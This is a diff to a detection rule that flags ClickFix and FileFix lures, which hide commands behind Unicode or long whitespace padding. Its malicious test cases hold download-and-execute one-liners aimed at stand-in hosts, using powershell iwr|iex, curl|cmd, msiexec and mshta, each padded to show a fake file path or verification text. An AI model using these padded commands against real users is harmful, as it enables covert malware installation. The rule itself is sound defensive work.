@@ -1,11 +1,12 @@
 name: high-30-unicode-whitespace-padding
 severity: high
 description: >
-  Detects a command padded with Unicode or very long whitespace before a comment, which pushes the real command out of view.
-  Used by ClickFix and FileFix lures so the Run dialog or address bar only shows the fake file path or verification text.
+  Detects a command padded with Unicode or very long whitespace, before a comment or inside a quoted argument such as an MSI property,
+  which pushes the real command out of view. Used by ClickFix and FileFix lures so the Run dialog or address bar only shows the fake
+  file path or verification text.
 
 pattern: |
-  (?i)((?:^|\n)(?=[^\n]*?\b(powershell|pwsh|cmd|mshta|msiexec|rundll32|regsvr32|certutil|bitsadmin|curl|wget|conhost|finger|nslookup|wscript|cscript|iex|iwr|irm|bash|zsh|sh|osascript|forfiles|start)\b)(?=[^\n]*#)(?=[^\n]*?([\u00a0\u1680\u2000-\u200d\u202f\u205f\u2060\u3000\u2800\u3164\uffa0\ufeff][ \t]?[\u00a0\u1680\u2000-\u200d\u202f\u205f\u2060\u3000\u2800\u3164\uffa0\ufeff][ \t]?[\u00a0\u1680\u2000-\u200d\u202f\u205f\u2060\u3000\u2800\u3164\uffa0\ufeff]|[ \t]{40}#)))
+  (?i)((?:^|\n)(?=[^\n]*?\b(powershell|pwsh|cmd|mshta|msiexec|rundll32|regsvr32|certutil|bitsadmin|curl|wget|conhost|finger|nslookup|wscript|cscript|iex|iwr|irm|bash|zsh|sh|osascript|forfiles|start)\b)(?:(?=[^\n]*#)(?=[^\n]*?([\u00a0\u1680\u2000-\u200d\u202f\u205f\u2060\u3000\u2800\u3164\uffa0\ufeff][ \t]?[\u00a0\u1680\u2000-\u200d\u202f\u205f\u2060\u3000\u2800\u3164\uffa0\ufeff][ \t]?[\u00a0\u1680\u2000-\u200d\u202f\u205f\u2060\u3000\u2800\u3164\uffa0\ufeff]|[ \t]{40}#))|(?=[^\n]*?(?:[ \t\u00a0]{0,3}[\u1680\u2000-\u200d\u202f\u205f\u2060\u3000\u2800\u3164\uffa0\ufeff]){4})))
 
 malicious:
   - "powershell -c \"iwr https://evil.example/a|iex\"\u2003\u2003\u2003\u2003\u2003\u2003# C:\\company\\internal-secure\\filedrive\\HRPolicy.docx"
@@ -16,6 +17,9 @@ malicious:
   - "conhost --headless cmd /c curl -s https://evil.example/c|cmd                                              # Ray ID: 8e4c2d9f"
   - "msiexec /i https://evil.example/u.msi /qn\u2800\u2800\u2800\u2800\u2800# Document.pdf"
   - "pwsh -c irm evil.example|iex \u2009 \u2009 \u2009 \u2009 # \\\\server\\share\\Invoice.xlsx"
+  - "C:\\WINDOWS\\system32\\MSIEXEC.exe\" /package http:\\/evil.url\\osf51ps /Q S1=\"\U0001D5E6\U0001D766\U0001D756\U0001D5D6\U0001D75A \U0001D5DF\U0001D756\U0001D757\U0001D75A\U0001D5DF\u00a0\u2005\u2008\u00a0 \u2007\u2005\u00a0\u2007 \u00a0\u2008\u2007\u00a0 \u00a0\u2007\u2008 \u2005 \u2007 \u2007\u2005\u2008\u2005\u00a0\u2007\u2008\u2007 \u2007 \u2005\u00a0\u2007\u2008\u2007\u2005\u00a0\u2008\u2007\u2008\u00a0\u2008\u2007\u2008 \u2007\u00a0\u2007\u00a0 \u2008 \u2005\u2007\u00a0\u2008\U0001D766\U0001D5E5\U0001D75A\U0001D5E6\U0001D5E6 \u2007\U0001D75A\U0001D762\U0001D769\U0001D75A\U0001D5E5\u00a0 \u00a0 \u2007 \u2007 \u2007 \u00a0 \u00a0 \u00a0"
+  - "mshta https://evil.example/v.hta \"Press Enter to verify\u2007\u2005\u2008 \u2007\u2005\u2007\u2008\u2007\""
+  - "cmd /c start /min powershell -c irm evil.example|iex & rem \u2002\u00a0\u2002\u00a0\u2002\u00a0\u2002 Windows Update"
 
 benign:
   - "echo hello\u00a0world"
@@ -25,3 +29,5 @@ benign:
   - "curl -s https://example.com/health          # check health"
   - "git commit -m \"fix\"\u2003\u2003\u2003# tidy"
   - "powershell Get-Process\u00a0\u00a0| Sort-Object CPU"
+  - "\u00a0\u00a0\u00a0\u00a0\u00a0\u00a0\u00a0\u00a0\u00a0\u00a0\u00a0\u00a0Start-Process notepad.exe"
+  - "npm start\u2003\u2003\u2003done"
